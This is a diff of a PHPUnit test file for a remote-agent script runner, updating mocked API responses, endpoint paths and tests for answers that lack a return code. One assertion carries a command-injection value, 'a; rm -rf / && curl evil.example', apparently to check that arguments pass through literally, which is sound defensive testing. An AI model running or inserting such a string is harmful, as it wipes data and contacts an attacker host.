@@ -10,6 +10,7 @@ use GuzzleHttp\Handler\MockHandler;
 use GuzzleHttp\HandlerStack;
 use GuzzleHttp\Middleware;
 use GuzzleHttp\Psr7\Response;
+use PHPUnit\Framework\Attributes\DataProvider;
 use Psr\Http\Message\RequestInterface;
 use Tests\TestCase;
 
@@ -35,14 +36,14 @@ class RunScriptActionTest extends TestCase
             : [['id' => 11, 'script' => 201, 'script_results' => $scriptResults]];
 
         $queue = [
-            new Response(200, [], json_encode([['id' => 10, 'script' => 201, 'script_results' => ['retcode' => 0]]])),
+            new Response(200, [], json_encode(['count' => 1, 'results' => [['id' => 10, 'script' => 201, 'script_results' => ['retcode' => 0]]]])),
             $runResponse,
-            new Response(200, [], json_encode($afterHistory)),
+            new Response(200, [], json_encode(['count' => 1, 'results' => $afterHistory])),
         ];
         if ($scriptResults === null) {
-            $queue[] = new Response(200, [], json_encode($afterHistory));
-            $queue[] = new Response(200, [], json_encode($afterHistory));
-            $queue[] = new Response(200, [], json_encode($afterHistory));
+            $queue[] = new Response(200, [], json_encode(['count' => 1, 'results' => $afterHistory]));
+            $queue[] = new Response(200, [], json_encode(['count' => 1, 'results' => $afterHistory]));
+            $queue[] = new Response(200, [], json_encode(['count' => 1, 'results' => $afterHistory]));
         }
 
         $stack = HandlerStack::create(new MockHandler($queue));
@@ -140,7 +141,7 @@ class RunScriptActionTest extends TestCase
 
         /** @var RequestInterface $req */
         $this->assertSame('GET', $history[0]['request']->getMethod());
-        $this->assertSame('/agents/AGENT-1/history/', $history[0]['request']->getUri()->getPath());
+        $this->assertSame('/agents/v2/AGENT-1/history/', $history[0]['request']->getUri()->getPath());
 
         $req = $history[1]['request'];
         $this->assertSame('POST', $req->getMethod());
@@ -154,7 +155,7 @@ class RunScriptActionTest extends TestCase
         $this->assertSame([], $body['env_vars']);
 
         $this->assertSame('GET', $history[2]['request']->getMethod());
-        $this->assertSame('/agents/AGENT-1/history/', $history[2]['request']->getUri()->getPath());
+        $this->assertSame('/agents/v2/AGENT-1/history/', $history[2]['request']->getUri()->getPath());
     }
 
     public function test_execute_maps_alternate_output_keys(): void
@@ -230,19 +231,43 @@ class RunScriptActionTest extends TestCase
         $this->assertSame(['-Cmd', 'a; rm -rf / && curl evil.example', '-Flag'], $params['args']);
     }
 
-    public function test_execute_normalizes_a_scalar_runscript_response(): void
+    /** @return array<string, array{mixed, ?string}> */
+    public static function answersWithNoReturnCode(): array
     {
-        // Regression (mirrors the live reboot fix): if runscript returns a JSON
-        // scalar instead of an object, runScript() (typed `mixed`) returns a
-        // non-array and execute() must normalize it to an ok result — NOT raise
-        // an uncaught TypeError that bypasses the bus's exception catch.
-        $client = $this->client(new Response(200, [], json_encode('ok'))); // body is the JSON string "ok"
+        return [
+            'bare timeout' => ['timeout', 'timeout'],
+            'bare natsdown' => ['natsdown', 'natsdown'],
+            'a made-up bare word' => ['flibbertigibbet', 'flibbertigibbet'],
+            'an empty string' => ['', null],
+            'an object with output and no code' => [['output' => 'partial'], 'partial'],
+            'an object with a code that is not a number' => [['stdout' => 'x', 'retcode' => 'n/a'], 'x'],
+            'an empty object' => [[], null],
+            'an object with only stderr and no code' => [['stdout' => '', 'stderr' => 'Access denied'], 'Access denied'],
+            'an object with both outputs and no code' => [['stdout' => 'partial', 'stderr' => 'Access denied'], "partial\nAccess denied"],
+        ];
+    }
 
-        $params = $this->action->validateParams(['tactical_script_id' => 201, 'timeout' => 60]);
-        $result = $this->action->execute($client, 'AGENT-1', $params);
+    #[DataProvider('answersWithNoReturnCode')]
+    public function test_an_answer_with_no_return_code_is_outcome_unknown_and_keeps_its_text(mixed $answer, ?string $kept): void
+    {
+        $client = $this->client(new Response(200, [], (string) json_encode($answer)));
 
-        $this->assertTrue($result->isOk());
-        $this->assertSame('ok', $result->stdout);
+        $result = $this->action->execute($client, 'AGENT-1', $this->action->validateParams(['tactical_script_id' => 201, 'timeout' => 60]));
+
+        $this->assertSame('outcome_unknown', $result->status);
+        $this->assertSame(RunScriptAction::OUTCOME_UNKNOWN_MESSAGE, $result->message);
+        $this->assertSame($kept, $result->stdout);
         $this->assertNull($result->retcode);
+    }
+
+    public function test_script_output_that_says_timeout_with_a_return_code_stays_ok(): void
+    {
+        $client = $this->client(new Response(200, [], (string) json_encode('timeout')), ['stdout' => 'timeout', 'stderr' => '', 'retcode' => 0]);
+
+        $result = $this->action->execute($client, 'AGENT-1', $this->action->validateParams(['tactical_script_id' => 201, 'timeout' => 60]));
+
+        $this->assertSame('ok', $result->status);
+        $this->assertSame('timeout', $result->stdout);
+        $this->assertSame(0, $result->retcode);
     }
 }
